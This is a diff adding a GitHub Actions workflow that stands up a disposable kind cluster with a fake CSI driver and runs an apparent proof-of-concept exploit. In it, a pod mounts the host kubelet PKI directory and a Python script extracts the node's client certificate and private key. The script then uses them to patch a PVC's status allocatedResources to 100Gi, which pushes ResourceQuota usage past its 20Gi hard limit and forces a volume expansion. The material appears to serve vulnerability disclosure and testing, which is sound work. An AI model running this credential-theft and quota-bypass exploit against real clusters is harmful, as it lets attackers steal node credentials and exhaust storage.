@@ -1,0 +1,530 @@
+name: Kubernetes PVC allocatedResources E2E
+
+on:
+  push:
+    branches:
+      - pvc-proof-public-e2e-20261223
+    paths:
+      - ".github/workflows/pvc-allocatedresources-e2e.yml"
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  e2e:
+    name: Real API server, Node identity, ResourceQuota and fake CSI
+    runs-on: ubuntu-latest
+    timeout-minutes: 40
+    steps:
+      - uses: actions/checkout@v4
+        name: Checkout isolated E2E branch
+
+      - uses: azure/setup-kubectl@v4
+        name: Install kubectl
+        with:
+          version: "v1.34.0"
+
+      - name: Create kind config
+        shell: bash
+        run: |
+          cat > kind.yaml <<'YAML'
+          kind: Cluster
+          apiVersion: kind.x-k8s.io/v1alpha4
+          name: pvc-e2e
+          nodes:
+            - role: control-plane
+              kubeadmConfigPatches:
+                - |
+                  kind: ClusterConfiguration
+                  apiServer:
+                    extraArgs:
+                      authorization-mode: Node,RBAC
+                      enable-admission-plugins: NamespaceLifecycle,LimitRanger,ServiceAccount,DefaultStorageClass,DefaultTolerationSeconds,NodeRestriction,ResourceQuota,MutatingAdmissionWebhook,ValidatingAdmissionWebhook
+            - role: worker
+          YAML
+
+      - uses: helm/kind-action@v1
+        name: Create disposable Kubernetes cluster
+        with:
+          cluster_name: pvc-e2e
+          version: v0.29.0
+          config: kind.yaml
+
+      - name: Build fake CSI gRPC controller
+        shell: bash
+        run: |
+          set -euxo pipefail
+          mkdir -p fake-csi
+          cat > fake-csi/go.mod <<'EOF'
+          module example.invalid/pvc-allocatedresources-fake-csi
+          go 1.23
+          require github.com/container-storage-interface/spec v1.11.0
+          EOF
+          cat > fake-csi/main.go <<'EOF'
+          package main
+          import (
+            "context"
+            "encoding/json"
+            "errors"
+            "log"
+            "net"
+            "os"
+            "path/filepath"
+            "time"
+            csi "github.com/container-storage-interface/spec/lib/go/csi"
+            "google.golang.org/grpc"
+            "google.golang.org/protobuf/types/known/wrapperspb"
+          )
+          const driverName = "e2e.test.csi"
+          type fakeCSI struct {
+            csi.UnimplementedIdentityServer
+            csi.UnimplementedControllerServer
+          }
+          type expandRecord struct {
+            Time string `json:"time"`
+            VolumeID string `json:"volume_id"`
+            RequiredBytes int64 `json:"required_bytes"`
+          }
+          func (*fakeCSI) GetPluginInfo(context.Context, *csi.GetPluginInfoRequest) (*csi.GetPluginInfoResponse, error) {
+            return &csi.GetPluginInfoResponse{Name: driverName, VendorVersion: "e2e-0.1.0"}, nil
+          }
+          func (*fakeCSI) GetPluginCapabilities(context.Context, *csi.GetPluginCapabilitiesRequest) (*csi.GetPluginCapabilitiesResponse, error) {
+            return &csi.GetPluginCapabilitiesResponse{Capabilities: []*csi.PluginCapability{{
+              Type: &csi.PluginCapability_Service_{Service: &csi.PluginCapability_Service{Type: csi.PluginCapability_Service_CONTROLLER_SERVICE}},
+            }}}, nil
+          }
+          func (*fakeCSI) Probe(context.Context, *csi.ProbeRequest) (*csi.ProbeResponse, error) {
+            return &csi.ProbeResponse{Ready: wrapperspb.Bool(true)}, nil
+          }
+          func (*fakeCSI) ControllerGetCapabilities(context.Context, *csi.ControllerGetCapabilitiesRequest) (*csi.ControllerGetCapabilitiesResponse, error) {
+            return &csi.ControllerGetCapabilitiesResponse{Capabilities: []*csi.ControllerServiceCapability{{
+              Type: &csi.ControllerServiceCapability_Rpc{Rpc: &csi.ControllerServiceCapability_RPC{Type: csi.ControllerServiceCapability_RPC_EXPAND_VOLUME}},
+            }}}, nil
+          }
+          func (*fakeCSI) ControllerExpandVolume(_ context.Context, req *csi.ControllerExpandVolumeRequest) (*csi.ControllerExpandVolumeResponse, error) {
+            if req.GetCapacityRange() == nil || req.GetCapacityRange().GetRequiredBytes() <= 0 {
+              return nil, errors.New("missing or non-positive CapacityRange.RequiredBytes")
+            }
+            record := expandRecord{Time: time.Now().UTC().Format(time.RFC3339Nano), VolumeID: req.GetVolumeId(), RequiredBytes: req.GetCapacityRange().GetRequiredBytes()}
+            raw, err := json.Marshal(record)
+            if err != nil { return nil, err }
+            raw = append(raw, byte(10))
+            f, err := os.OpenFile("/logs/expand.jsonl", os.O_CREATE|os.O_APPEND|os.O_WRONLY, 0644)
+            if err != nil { return nil, err }
+            _, writeErr := f.Write(raw)
+            closeErr := f.Close()
+            if writeErr != nil { return nil, writeErr }
+            if closeErr != nil { return nil, closeErr }
+            log.Printf("CSI_CONTROLLER_EXPAND_REQUEST %s", string(raw))
+            return &csi.ControllerExpandVolumeResponse{CapacityBytes: record.RequiredBytes, NodeExpansionRequired: false}, nil
+          }
+          func main() {
+            socket := "/csi/csi.sock"
+            if err := os.MkdirAll(filepath.Dir(socket), 0755); err != nil { log.Fatal(err) }
+            if err := os.MkdirAll("/logs", 0777); err != nil { log.Fatal(err) }
+            _ = os.Remove(socket)
+            listener, err := net.Listen("unix", socket)
+            if err != nil { log.Fatal(err) }
+            if err := os.Chmod(socket, 0666); err != nil { log.Fatal(err) }
+            server := grpc.NewServer()
+            csi.RegisterIdentityServer(server, &fakeCSI{})
+            csi.RegisterControllerServer(server, &fakeCSI{})
+            log.Printf("FAKE_CSI_READY driver=%s socket=%s", driverName, socket)
+            if err := server.Serve(listener); err != nil { log.Fatal(err) }
+          }
+          EOF
+          cat > fake-csi/Dockerfile <<'EOF'
+          FROM golang:1.23.2 AS build
+          WORKDIR /src
+          COPY go.mod ./
+          RUN go mod tidy
+          COPY main.go ./
+          RUN CGO_ENABLED=0 GOOS=linux GOARCH=amd64 go build -trimpath -o /out/fake-csi .
+          FROM alpine:3.20
+          COPY --from=build /out/fake-csi /usr/local/bin/fake-csi
+          RUN mkdir -p /csi /logs && chmod 0777 /csi /logs
+          ENTRYPOINT ["/usr/local/bin/fake-csi"]
+          EOF
+          docker build -t pvc-allocatedresources-fake-csi:local fake-csi
+          kind load docker-image pvc-allocatedresources-fake-csi:local --name pvc-e2e
+
+      - name: Deploy fake CSI and production external-resizer
+        shell: bash
+        run: |
+          set -euxo pipefail
+          cat > mock-csi.yaml <<'YAML'
+          apiVersion: v1
+          kind: ServiceAccount
+          metadata:
+            name: e2e-csi-resizer
+            namespace: kube-system
+          ---
+          apiVersion: rbac.authorization.k8s.io/v1
+          kind: ClusterRoleBinding
+          metadata:
+            name: e2e-csi-resizer-cluster-admin
+          subjects:
+            - kind: ServiceAccount
+              name: e2e-csi-resizer
+              namespace: kube-system
+          roleRef:
+            apiGroup: rbac.authorization.k8s.io
+            kind: ClusterRole
+            name: cluster-admin
+          ---
+          apiVersion: storage.k8s.io/v1
+          kind: CSIDriver
+          metadata:
+            name: e2e.test.csi
+          spec:
+            attachRequired: false
+            podInfoOnMount: false
+            volumeLifecycleModes:
+              - Persistent
+          ---
+          apiVersion: apps/v1
+          kind: Deployment
+          metadata:
+            name: mock-csi
+            namespace: kube-system
+          spec:
+            replicas: 1
+            selector:
+              matchLabels:
+                app: mock-csi
+            template:
+              metadata:
+                labels:
+                  app: mock-csi
+              spec:
+                serviceAccountName: e2e-csi-resizer
+                tolerations:
+                  - operator: Exists
+                containers:
+                  - name: fake-csi
+                    image: pvc-allocatedresources-fake-csi:local
+                    imagePullPolicy: IfNotPresent
+                    volumeMounts:
+                      - name: socket-dir
+                        mountPath: /csi
+                      - name: log-dir
+                        mountPath: /logs
+                  - name: csi-resizer
+                    image: registry.k8s.io/sig-storage/csi-resizer:v1.13.2
+                    imagePullPolicy: IfNotPresent
+                    args:
+                      - --csi-address=/csi/csi.sock
+                      - --v=5
+                      - --leader-election=false
+                      - --timeout=30s
+                    volumeMounts:
+                      - name: socket-dir
+                        mountPath: /csi
+                volumes:
+                  - name: socket-dir
+                    emptyDir: {}
+                  - name: log-dir
+                    emptyDir: {}
+          YAML
+          kubectl apply -f mock-csi.yaml
+          kubectl -n kube-system rollout status deployment/mock-csi --timeout=240s
+          kubectl -n kube-system logs deployment/mock-csi -c fake-csi --tail=20
+          kubectl -n kube-system logs deployment/mock-csi -c csi-resizer --tail=40
+
+      - name: Run real node-credential, quota and CSI E2E assertions
+        shell: bash
+        run: |
+          set -euxo pipefail
+          kubectl get nodes -o wide
+          WORKER_NODE="$(kubectl get nodes -o name | grep worker | sed 's|node/||' | head -1)"
+          test -n "$WORKER_NODE"
+          echo "WORKER_NODE=$WORKER_NODE"
+
+          cat > storage.yaml <<'YAML'
+          apiVersion: v1
+          kind: Namespace
+          metadata:
+            name: pvc-attack
+          ---
+          apiVersion: v1
+          kind: ResourceQuota
+          metadata:
+            name: e2e-storage-quota
+            namespace: pvc-attack
+          spec:
+            hard:
+              requests.storage: 20Gi
+          ---
+          apiVersion: storage.k8s.io/v1
+          kind: StorageClass
+          metadata:
+            name: e2e-csi
+          provisioner: e2e.test.csi
+          allowVolumeExpansion: true
+          volumeBindingMode: Immediate
+          reclaimPolicy: Retain
+          ---
+          apiVersion: v1
+          kind: PersistentVolume
+          metadata:
+            name: victim-pv
+          spec:
+            capacity:
+              storage: 10Gi
+            accessModes:
+              - ReadWriteOnce
+            persistentVolumeReclaimPolicy: Retain
+            storageClassName: e2e-csi
+            claimRef:
+              namespace: pvc-attack
+              name: victim
+            csi:
+              driver: e2e.test.csi
+              volumeHandle: static-victim-volume
+              fsType: ext4
+          ---
+          apiVersion: v1
+          kind: PersistentVolumeClaim
+          metadata:
+            name: victim
+            namespace: pvc-attack
+          spec:
+            accessModes:
+              - ReadWriteOnce
+            storageClassName: e2e-csi
+            volumeName: victim-pv
+            resources:
+              requests:
+                storage: 10Gi
+          ---
+          apiVersion: v1
+          kind: PersistentVolumeClaim
+          metadata:
+            name: unrelated
+            namespace: pvc-attack
+          spec:
+            accessModes:
+              - ReadWriteOnce
+            storageClassName: e2e-csi
+            resources:
+              requests:
+                storage: 1Gi
+          YAML
+          kubectl apply -f storage.yaml
+          kubectl wait --for=jsonpath='{.status.phase}'=Bound pvc/victim -n pvc-attack --timeout=180s
+
+          wait_quota() {
+            local expected="$1"
+            local value=""
+            for i in $(seq 1 90); do
+              value="$(kubectl get resourcequota e2e-storage-quota -n pvc-attack -o jsonpath='{.status.used.requests.storage}' 2>/dev/null || true)"
+              echo "quota_used[$i]=$value expected=$expected"
+              [[ "$value" == "$expected" ]] && return 0
+              sleep 2
+            done
+            kubectl get resourcequota e2e-storage-quota -n pvc-attack -o yaml
+            return 1
+          }
+          echo "=== Initial quota must be 11Gi ==="
+          wait_quota 11Gi
+
+          cat > relation-pod.yaml <<'YAML'
+          apiVersion: v1
+          kind: Pod
+          metadata:
+            name: pvc-relation-pod
+            namespace: pvc-attack
+          spec:
+            nodeName: WORKER_NODE_PLACEHOLDER
+            restartPolicy: Never
+            containers:
+              - name: pause
+                image: registry.k8s.io/pause:3.10
+            volumes:
+              - name: claim
+                persistentVolumeClaim:
+                  claimName: victim
+          YAML
+          sed -i "s/WORKER_NODE_PLACEHOLDER/$WORKER_NODE/g" relation-pod.yaml
+          kubectl apply -f relation-pod.yaml
+
+          cat > patch.py <<'PY'
+          import json, os, re, ssl, sys, time, urllib.error, urllib.request
+          namespace = "pvc-attack"
+          base = f"https://kubernetes.default.svc/api/v1/namespaces/{namespace}/persistentvolumeclaims"
+          with open("/host-pki/kubelet-client-current.pem", "r", encoding="ascii") as f:
+              pem = f.read()
+          cert = re.search(r"-----BEGIN CERTIFICATE-----.*?-----END CERTIFICATE-----", pem, re.S)
+          key = re.search(r"-----BEGIN [A-Z0-9 ]*PRIVATE KEY-----.*?-----END [A-Z0-9 ]*PRIVATE KEY-----", pem, re.S)
+          if not cert or not key:
+              raise SystemExit("FAIL: kubelet client certificate/key not found")
+          with open("/tmp/node.crt", "w") as f: f.write(cert.group(0) + chr(10))
+          with open("/tmp/node.key", "w") as f: f.write(key.group(0) + chr(10))
+          os.chmod("/tmp/node.crt", 0o600)
+          os.chmod("/tmp/node.key", 0o600)
+          ctx = ssl.create_default_context(cafile="/var/run/secrets/kubernetes.io/serviceaccount/ca.crt")
+          ctx.load_cert_chain("/tmp/node.crt", "/tmp/node.key")
+          patch = {"status": {
+              "capacity": {"storage": "1Gi"},
+              "allocatedResources": {"storage": "100Gi"},
+              "allocatedResourceStatuses": {"storage": "NodeResizeInfeasible"}
+          }}
+          def send(name):
+              req = urllib.request.Request(
+                  f"{base}/{name}/status",
+                  data=json.dumps(patch).encode(),
+                  headers={"Content-Type": "application/merge-patch+json"},
+                  method="PATCH")
+              try:
+                  with urllib.request.urlopen(req, context=ctx, timeout=20) as r:
+                      return r.status, r.read().decode()
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode()
+          deadline = time.time() + 120
+          while time.time() < deadline:
+              status, body = send("victim")
+              if 200 <= status < 300:
+                  print("NODE_IDENTITY_POSITIVE_PATCH=HTTP_200")
+                  print("PATCHED_STATUS=" + json.dumps(json.loads(body).get("status", {}), sort_keys=True))
+                  break
+              if status != 403:
+                  print(body, file=sys.stderr)
+                  raise SystemExit(f"FAIL: related PVC status PATCH HTTP {status}")
+              time.sleep(2)
+          else:
+              raise SystemExit("FAIL: node identity was never authorized for related PVC")
+          status, body = send("unrelated")
+          if status != 403:
+              print(body, file=sys.stderr)
+              raise SystemExit(f"FAIL: unrelated PVC must be forbidden, got HTTP {status}")
+          print("NODE_IDENTITY_NEGATIVE_CONTROL=HTTP_403")
+          PY
+
+          kubectl create configmap node-patch-script -n pvc-attack --from-file=patch.py=patch.py
+          cat > node-writer.yaml <<'YAML'
+          apiVersion: v1
+          kind: Pod
+          metadata:
+            name: node-credential-writer
+            namespace: pvc-attack
+          spec:
+            nodeName: WORKER_NODE_PLACEHOLDER
+            restartPolicy: Never
+            containers:
+              - name: writer
+                image: python:3.12-slim
+                imagePullPolicy: IfNotPresent
+                command: ["sh", "-c", "sleep infinity"]
+                securityContext:
+                  runAsUser: 0
+                  allowPrivilegeEscalation: false
+                volumeMounts:
+                  - name: kubelet-pki
+                    mountPath: /host-pki
+                    readOnly: true
+                  - name: patch-script
+                    mountPath: /scripts
+                    readOnly: true
+            volumes:
+              - name: kubelet-pki
+                hostPath:
+                  path: /var/lib/kubelet/pki
+                  type: Directory
+              - name: patch-script
+                configMap:
+                  name: node-patch-script
+                  defaultMode: 0444
+          YAML
+          sed -i "s/WORKER_NODE_PLACEHOLDER/$WORKER_NODE/g" node-writer.yaml
+          kubectl apply -f node-writer.yaml
+          kubectl wait --for=condition=Ready pod/node-credential-writer -n pvc-attack --timeout=240s
+          kubectl exec -n pvc-attack node-credential-writer -c writer -- python /scripts/patch.py
+
+          echo "=== Quota must become 101Gi despite hard=20Gi ==="
+          wait_quota 101Gi
+          echo "RESOURCEQUOTA_STATUS_USED=101Gi"
+          echo "RESOURCEQUOTA_HARD=20Gi"
+
+          cat > extra-pvc.yaml <<'YAML'
+          apiVersion: v1
+          kind: PersistentVolumeClaim
+          metadata:
+            name: should-be-denied
+            namespace: pvc-attack
+          spec:
+            accessModes:
+              - ReadWriteOnce
+            storageClassName: e2e-csi
+            resources:
+              requests:
+                storage: 1Gi
+          YAML
+          set +e
+          kubectl create -f extra-pvc.yaml > /tmp/extra-pvc.log 2>&1
+          rc=$?
+          set -e
+          cat /tmp/extra-pvc.log
+          if [[ "$rc" -eq 0 ]] || ! grep -qiE 'exceeded quota|requests.storage' /tmp/extra-pvc.log; then
+            echo "FAIL: extra PVC was not rejected by ResourceQuota"
+            exit 1
+          fi
+          echo "RESOURCEQUOTA_NEGATIVE_CREATE=REJECTED_AS_EXPECTED"
+
+          expected=107374182400
+          expand_log=""
+          for i in $(seq 1 120); do
+            expand_log="$(kubectl exec -n kube-system deployment/mock-csi -c fake-csi -- cat /logs/expand.jsonl 2>/dev/null || true)"
+            grep -qF "\"required_bytes\":$expected" <<<"$expand_log" && break
+            sleep 2
+          done
+          printf '%s
+' "$expand_log"
+          if ! grep -qF "\"required_bytes\":$expected" <<<"$expand_log"; then
+            kubectl -n kube-system logs deployment/mock-csi -c csi-resizer --tail=400 || true
+            echo "FAIL: fake CSI did not receive required_bytes=$expected"
+            exit 1
+          fi
+          echo "CSI_CONTROLLER_EXPAND_REQUIRED_BYTES=$expected"
+
+          pv_capacity=""
+          for i in $(seq 1 90); do
+            pv_capacity="$(kubectl get pv victim-pv -o jsonpath='{.spec.capacity.storage}' 2>/dev/null || true)"
+            echo "pv_capacity[$i]=$pv_capacity"
+            [[ "$pv_capacity" == "100Gi" ]] && break
+            sleep 2
+          done
+          if [[ "$pv_capacity" != "100Gi" ]]; then
+            kubectl get pv victim-pv -o yaml
+            echo "FAIL: expected PV capacity 100Gi, got $pv_capacity"
+            exit 1
+          fi
+
+          kubectl get pvc -n pvc-attack -o wide
+          kubectl get pv victim-pv -o yaml
+          kubectl get resourcequota e2e-storage-quota -n pvc-attack -o yaml
+          kubectl -n kube-system logs deployment/mock-csi -c fake-csi --tail=100
+          kubectl -n kube-system logs deployment/mock-csi -c csi-resizer --tail=200
+          echo "E2E_RESULT=PASS"
+
+      - name: Collect diagnostics
+        if: always()
+        shell: bash
+        run: |
+          set +e
+          mkdir -p evidence
+          kubectl get nodes -o wide > evidence/nodes.txt 2>&1
+          kubectl get pods -A -o wide > evidence/pods.txt 2>&1
+          kubectl get pv,pvc,resourcequota -A -o yaml > evidence/storage-state.yaml 2>&1
+          kubectl -n kube-system logs deployment/mock-csi -c fake-csi --tail=500 > evidence/fake-csi.log 2>&1
+          kubectl -n kube-system logs deployment/mock-csi -c csi-resizer --tail=800 > evidence/external-resizer.log 2>&1
+          kind export logs evidence/kind-logs --name pvc-e2e 2>&1 || true
+
+      - uses: actions/upload-artifact@v4
+        name: Upload E2E evidence
+        if: always()
+        with:
+          name: pvc-allocatedresources-e2e-evidence
+          path: evidence
+          if-no-files-found: warn
+          retention-days: 7
